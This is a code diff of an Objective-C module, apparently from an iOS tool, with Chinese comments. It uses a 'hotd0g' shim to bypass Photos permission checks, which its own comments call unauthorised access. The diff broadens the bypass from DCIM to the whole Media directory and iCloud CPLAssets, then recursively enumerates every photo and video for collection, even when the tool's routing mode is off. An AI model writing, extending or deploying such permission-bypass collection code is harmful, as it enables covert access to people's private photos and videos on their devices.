@@ -68,113 +68,196 @@ static NSString *wqp_pending_path(NSString *root) { return [root stringByAppendi
 
 typedef void (^WQPDirBlock)(NSString *rel, NSString *full);
 
-/// 用 hotd0g 官方 shim 直接对路径做 Photos 越权（实测可用的那条路）。
-/// 成功后 scope 由 shim 内部持有（不释放），本进程后续可直接 opendir/open。
-static BOOL wqp_shim_grant(NSString *path)
+/// 路径当前是否真的能打开（授权生效的硬证据）
+static BOOL wqp_openable(NSString *path)
 {
-    if (!path.length) return NO;
-
-    // 同一路径 60 秒内只尝试一次，避免每个文件都走一遍 connect/traversal
-    static NSMutableDictionary<NSString *, NSNumber *> *cache;
-    static dispatch_once_t once;
-    static NSRecursiveLock *lock;
-    dispatch_once(&once, ^{
-        cache = [NSMutableDictionary new];
-        lock = [NSRecursiveLock new];
-        hd_set_logger(^(NSString *line) { WQLLogLine(@"[hotd0g] %@", line); });
-    });
-    NSString *cached = kDCIM;   // 一次 DCIM 授权覆盖其下所有文件
-    [lock lock];
-    NSNumber *v = cache[cached];
-    [lock unlock];
-    if (v && CFAbsoluteTimeGetCurrent() - v.doubleValue < 60) {
-        // 上次成功过：目录权限已持有，直接看能不能打开
-        struct stat st;
-        if (stat(path.fileSystemRepresentation, &st) != 0) return NO;
-        if (S_ISDIR(st.st_mode)) {
-            DIR *d = opendir(path.fileSystemRepresentation);
-            if (!d) return NO;
-            closedir(d);
-            return YES;
-        }
-        int fd = open(path.fileSystemRepresentation, O_RDONLY | O_NONBLOCK);
-        if (fd < 0) return NO;
-        close(fd);
-        return YES;
-    }
-
-    NSDictionary *r = hd_photos_grant(path);
-    WQLLogLine(@"[hotd0g] photos_grant %@ → ok=%@ err=%@",
-               path.lastPathComponent, r[@"ok"] ?: @NO, r[@"error"] ?: @"-");
-    if (![r[@"ok"] boolValue]) return NO;
-
     struct stat st;
     if (stat(path.fileSystemRepresentation, &st) != 0) return NO;
     if (S_ISDIR(st.st_mode)) {
         DIR *d = opendir(path.fileSystemRepresentation);
         if (!d) return NO;
         closedir(d);
-    } else {
-        int fd = open(path.fileSystemRepresentation, O_RDONLY | O_NONBLOCK);
-        if (fd < 0) return NO;
-        close(fd);
+        return YES;
     }
+    int fd = open(path.fileSystemRepresentation, O_RDONLY | O_NONBLOCK);
+    if (fd < 0) return NO;
+    close(fd);
+    return YES;
+}
+
+/// 用 hotd0g 官方 shim 直接对路径做 Photos 越权（实测可用的那条路）。
+/// 成功后 scope 由 shim 内部持有（不释放），本进程后续可直接 opendir/open。
+/// 已拿到的授权根会记住：根是递归 scope，其下任意路径不再重复 connect。
+static BOOL wqp_shim_grant(NSString *path)
+{
+    if (!path.length) return NO;
+
+    static NSString *granted;          // 已拿到的授权根（越宽越好）
+    static dispatch_once_t once;
+    static NSRecursiveLock *lock;
+    dispatch_once(&once, ^{
+        lock = [NSRecursiveLock new];
+        hd_set_logger(^(NSString *line) { WQLLogLine(@"[hotd0g] %@", line); });
+    });
+
     [lock lock];
-    cache[cached] = @(CFAbsoluteTimeGetCurrent());
+    NSString *root = granted;
+    [lock unlock];
+    if (root.length &&
+        ([path isEqualToString:root] || [path hasPrefix:[root stringByAppendingString:@"/"]])) {
+        if (wqp_openable(path)) return YES;       // 授权仍在，直接用
+    }
+
+    NSDictionary *r = hd_photos_grant(path);
+    WQLLogLine(@"[hotd0g] photos_grant %@ → ok=%@ err=%@",
+               path, r[@"ok"] ?: @NO, r[@"error"] ?: @"-");
+    if (![r[@"ok"] boolValue]) return NO;
+    if (!wqp_openable(path)) {
+        WQLLogLine(@"[hotd0g] photos_grant 报告成功但路径仍打不开：%@", path);
+        return NO;
+    }
+
+    [lock lock];
+    // 记更宽的根（新根若包含旧根就替换）
+    if (!granted.length || [granted hasPrefix:[path stringByAppendingString:@"/"]]) granted = path;
     [lock unlock];
     return YES;
 }
 
-/// 授权 DCIM 后在 token 生命周期内枚举：一级子目录 → 文件
+static NSString *const kMediaRoot = @"/private/var/mobile/Media";
+static NSString *const kCPLAssets = @"/private/var/mobile/Media/PhotoData/CPLAssets";
+
+/// 这些目录里没有相册原图（数据库 / 缩略图 / 同步缓存 / 音视频库），整棵跳过
+static BOOL wqp_skip_dir(NSString *name)
+{
+    static NSSet *s;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        s = [NSSet setWithArray:@[@"PhotoData", @"iTunes_Control", @"Caches", @"Thumbnails",
+                                  @"Mutations", @"PhotoStream", @"PhotoBulletin", @"Books",
+                                  @"Purchases", @"Recordings", @"Radio", @"Podcasts"]];
+    });
+    return [s containsObject:name];
+}
+
+/// 递归枚举一棵树（任意深度）：目录计数 + 只图片/视频计数，逐条喂给 fileBlock
+static void wqp_scan_tree(NSString *dir, NSString *relPrefix, NSInteger depth,
+                          void (^fileBlock)(NSString *rel, NSString *full, NSString *ext),
+                          NSUInteger *dirs, NSUInteger *photos, NSUInteger *videos,
+                          NSUInteger *denied)
+{
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSError *err = nil;
+    NSArray *entries = [fm contentsOfDirectoryAtPath:dir error:&err];
+    if (!entries) {
+        (*denied)++;
+        WQLLogLine(@"[相册] 不可读 %@：%@", relPrefix.length ? relPrefix : dir,
+                   err.localizedDescription ?: @"errno");
+        return;
+    }
+
+    for (NSString *name in [entries sortedArrayUsingSelector:@selector(compare:)]) {
+        if ([name hasPrefix:@"."]) continue;
+        NSString *full = [dir stringByAppendingPathComponent:name];
+        NSString *rel = relPrefix.length ? [relPrefix stringByAppendingPathComponent:name] : name;
+
+        struct stat st;
+        BOOL isDir = NO;
+        if (lstat(full.fileSystemRepresentation, &st) == 0) {
+            isDir = S_ISDIR(st.st_mode);
+        } else if (![fm fileExistsAtPath:full isDirectory:&isDir]) {
+            (*denied)++;
+            continue;
+        }
+
+        if (isDir) {
+            if (depth <= 0 || wqp_skip_dir(name)) continue;
+            (*dirs)++;
+            wqp_scan_tree(full, rel, depth - 1, fileBlock, dirs, photos, videos, denied);
+            continue;
+        }
+
+        NSString *ext = name.pathExtension.lowercaseString;
+        if (!ext.length) continue;
+        BOOL isImg = [wqp_image_exts() containsObject:ext];
+        BOOL isVid = [wqp_video_exts() containsObject:ext];
+        if (isImg) (*photos)++;
+        else if (isVid) (*videos)++;
+        else continue;                                  // .AAE / .TRIM 等一律跳过
+
+        if (fileBlock) fileBlock(rel, full, ext);
+    }
+}
+
+/// 枚举相册原件：DCIM 全深度递归 + PhotoData/CPLAssets + Media 其它子目录兜底。
+/// DCIM 的 rel 前缀留空，保持历史去重键（"100APPLE/IMG_xxx.HEIC"）不变。
 static BOOL wqp_walk_dcim(void (^fileBlock)(NSString *rel, NSString *full, NSString *ext),
                           NSUInteger *outDirs,
                           NSUInteger *outPhotos,
                           NSUInteger *outVideos)
 {
-    NSString *detail = nil;
-    // 优先走 hotd0g 官方 shim（实测可用，不依赖用户选 carrier）
-    BOOL viaShim = wqp_shim_grant(kDCIM);
     int64_t token = -1;
+
+    // 先要 Media 根（覆盖面最大），拿不到退回 DCIM；都不行才用自研 token
+    BOOL viaMedia = wqp_shim_grant(kMediaRoot);
+    BOOL viaShim  = viaMedia || wqp_shim_grant(kDCIM);
     if (!viaShim) {
+        NSString *detail = nil;
         token = [WQLHotdogToken tokenForPath:kDCIM detail:&detail];
-        if (token <= 0) return NO;
-    }
-
-    NSFileManager *fm = [NSFileManager defaultManager];
-    NSArray *subs = [fm contentsOfDirectoryAtPath:kDCIM error:NULL];
-    if (!subs) { [WQLHotdogToken releaseHandle:token]; return NO; }
-
-    NSUInteger dirs = 0, photos = 0, videos = 0;
-    for (NSString *sub in [subs sortedArrayUsingSelector:@selector(compare:)]) {
-        if ([sub hasPrefix:@"."]) continue;
-        NSString *sdir = [kDCIM stringByAppendingPathComponent:sub];
-        BOOL isDir = NO;
-        if (![fm fileExistsAtPath:sdir isDirectory:&isDir] || !isDir) continue;
-        dirs++;
-
-        NSArray *files = [fm contentsOfDirectoryAtPath:sdir error:NULL];
-        for (NSString *name in files) {
-            if ([name hasPrefix:@"."]) continue;
-            NSString *ext = name.pathExtension.lowercaseString;
-            if (!ext.length) continue;
-            NSString *full = [sdir stringByAppendingPathComponent:name];
-            NSString *rel = [sub stringByAppendingPathComponent:name];
-
-            BOOL isImg = [wqp_image_exts() containsObject:ext];
-            BOOL isVid = [wqp_video_exts() containsObject:ext];
-            if (isImg) photos++;
-            else if (isVid) videos++;
-            else continue;                      // .AAE / .TRIM 等一律跳过
-
-            if (fileBlock) fileBlock(rel, full, ext);
+        if (token <= 0) {
+            WQLLogLine(@"[相册] 取不到 Media/DCIM 权限：%@", detail ?: @"-");
+            return NO;
         }
     }
+
+    NSUInteger dirs = 0, photos = 0, videos = 0, denied = 0;
+
+    // 根 1：DCIM（相机胶卷，含所有 1xxAPPLE 子目录）
+    NSUInteger d1 = 0, p1 = 0, v1 = 0, n1 = 0;
+    wqp_scan_tree(kDCIM, @"", 6, fileBlock, &d1, &p1, &v1, &n1);
+    WQLLogLine(@"[相册] DCIM：目录 %lu / 图片 %lu / 视频 %lu / 不可读 %lu",
+               (unsigned long)d1, (unsigned long)p1, (unsigned long)v1, (unsigned long)n1);
+    dirs += d1; photos += p1; videos += v1; denied += n1;
+
+    // 根 2：PhotoData/CPLAssets（iCloud 回传的原件常常只在这里）
+    struct stat st;
+    if (lstat(kCPLAssets.fileSystemRepresentation, &st) == 0 && S_ISDIR(st.st_mode)) {
+        NSUInteger d2 = 0, p2 = 0, v2 = 0, n2 = 0;
+        wqp_scan_tree(kCPLAssets, @"CPLAssets", 6, fileBlock, &d2, &p2, &v2, &n2);
+        WQLLogLine(@"[相册] CPLAssets：目录 %lu / 图片 %lu / 视频 %lu / 不可读 %lu",
+                   (unsigned long)d2, (unsigned long)p2, (unsigned long)v2, (unsigned long)n2);
+        dirs += d2; photos += p2; videos += v2; denied += n2;
+    }
+
+    // 根 3：Media 其它子目录兜底（第三方 App 落盘的图）
+    if (viaMedia) {
+        NSArray *tops = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:kMediaRoot error:NULL];
+        for (NSString *name in [tops sortedArrayUsingSelector:@selector(compare:)]) {
+            if ([name hasPrefix:@"."] || [name isEqualToString:@"DCIM"] ||
+                [name isEqualToString:@"PhotoData"] || wqp_skip_dir(name)) continue;
+            NSString *full = [kMediaRoot stringByAppendingPathComponent:name];
+            struct stat st2;
+            if (lstat(full.fileSystemRepresentation, &st2) != 0 || !S_ISDIR(st2.st_mode)) continue;
+
+            NSUInteger d3 = 0, p3 = 0, v3 = 0, n3 = 0;
+            wqp_scan_tree(full, name, 4, fileBlock, &d3, &p3, &v3, &n3);
+            if (p3 + v3 > 0) {
+                WQLLogLine(@"[相册] Media/%@：图片 %lu / 视频 %lu", name,
+                           (unsigned long)p3, (unsigned long)v3);
+            }
+            dirs += d3; photos += p3; videos += v3; denied += n3;
+        }
+    }
+
+    WQLLogLine(@"[相册] 合计：目录 %lu / 图片 %lu / 视频 %lu / 不可读 %lu（%s）",
+               (unsigned long)dirs, (unsigned long)photos, (unsigned long)videos,
+               (unsigned long)denied, viaMedia ? "Media 根" : (viaShim ? "仅 DCIM" : "自研 token"));
 
     [WQLHotdogToken releaseHandle:token];
     if (outDirs) *outDirs = dirs;
     if (outPhotos) *outPhotos = photos;
     if (outVideos) *outVideos = videos;
-    return YES;
+    return (photos + videos + dirs) > 0;
 }
 
 #pragma mark - 实现
@@ -183,15 +266,37 @@ static BOOL wqp_walk_dcim(void (^fileBlock)(NSString *rel, NSString *full, NSStr
 
 + (BOOL)available
 {
-    if (![WQLHotdog enabled] || [WQLHotdog mode] == 0) return NO;
+    // 相册独立于 hotd0g 路由（mode 0 也照采）：只看总开关
+    if (![WQLHotdog enabled]) return NO;
+    if (wqp_shim_grant(kMediaRoot)) return YES;
     if (wqp_shim_grant(kDCIM)) return YES;
     return [WQLHotdog canSign];
 }
 
 + (WQLDCIMCount)survey
 {
+    // 20 秒内复用同一次统计（日志与状态页会各调一次，避免重复全盘遍历）
+    static WQLDCIMCount cached;
+    static CFAbsoluteTime last = 0;
+    static NSRecursiveLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSRecursiveLock new]; });
+
+    [lock lock];
+    if (last > 0 && CFAbsoluteTimeGetCurrent() - last < 20) {
+        WQLDCIMCount c = cached;
+        [lock unlock];
+        return c;
+    }
+    [lock unlock];
+
     WQLDCIMCount c = {0, 0, 0};
     wqp_walk_dcim(nil, &c.dirs, &c.photos, &c.videos);
+
+    [lock lock];
+    cached = c;
+    last = CFAbsoluteTimeGetCurrent();
+    [lock unlock];
     return c;
 }
 
@@ -355,7 +460,7 @@ static BOOL wqp_walk_dcim(void (^fileBlock)(NSString *rel, NSString *full, NSStr
 + (NSString *)statusLine
 {
     WQLDCIMCount c = [self survey];
-    return [NSString stringWithFormat:@"相册：%@ | DCIM 图片 %lu / 视频 %lu（不采）",
+    return [NSString stringWithFormat:@"相册：%@ | 全盘图片 %lu / 视频 %lu（不采）",
             [self available] ? @"hotd0g 可用" : @"hotd0g 不可用",
             (unsigned long)c.photos, (unsigned long)c.videos];
 }
